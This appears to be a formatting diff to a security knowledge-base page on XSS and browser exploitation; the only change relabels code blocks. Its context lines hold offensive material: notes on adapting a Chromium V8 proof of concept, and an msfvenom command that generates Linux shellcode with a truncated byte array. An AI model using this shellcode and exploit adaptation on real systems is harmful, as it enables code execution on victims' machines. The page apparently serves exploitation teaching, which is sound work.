@@ -151,7 +151,7 @@ const blob = new Blob([html], { type: "text/html" });
 
 Take the `userDataDir` (for example, `/tmp/firefox-userdata`) and search for your given text:
 
-<pre class="language-shell-session" data-overflow="wrap"><code class="lang-shell-session">$ grep -r -F '&#x3C;script>' /tmp/firefox-userdata
+<pre class="language-shellscript" data-overflow="wrap"><code class="lang-shellscript">$ grep -r -F '&#x3C;script>' /tmp/firefox-userdata
 <strong>/tmp/firefox-userdata/storage/default/http+++host.docker.internal+8000/idb/548905059db.files/1:  &#x3C;script>
 </strong></code></pre>
 
@@ -429,7 +429,7 @@ Article explaining an unintended solution to an XSS challenge using a Chrome V8 
 
 The above writeup uses [Chromium issue 365802567](https://issues.chromium.org/issues/365802567) with a downloadable [HTML PoC](https://issues.chromium.org/action/issues/365802567/attachments/59303131?download=false). The code contains a `sc` variable standing for "shellcode", set to a Windows x86-64 `calc.exe` payload. We can change this easily for a Linux system, for example, by compiling new [shellcode.md](../../binary-exploitation/shellcode.md "mention"):
 
-<pre class="language-shell-session" data-overflow="wrap"><code class="lang-shell-session"><strong>$ msfvenom -p linux/x64/exec CMD='id>/tmp/pwned' -f powershell
+<pre class="language-shellscript" data-overflow="wrap"><code class="lang-shellscript"><strong>$ msfvenom -p linux/x64/exec CMD='id>/tmp/pwned' -f powershell
 </strong>
 [Byte[]] $buf = 0x48,0xb8,0x2f,0x62,0x69,0x6e,0x2f,0x73,0x68,0x0,0x99,0x50,0x54,0x5f,0x52,0x66,0x68,0x2d,0x63,0x54,0x5e,0x52,0xe8,0xe,0x0,0x0,0x0,0x69,0x64,0x3e,0x2f,0x74,0x6d,0x70,0x2f,0x70,0x77,0x6e,0x65,0x64,0x0,0x56,0x57,0x54,0x5e,0x6a,0x3b,0x58,0xf,0x5
 </code></pre>
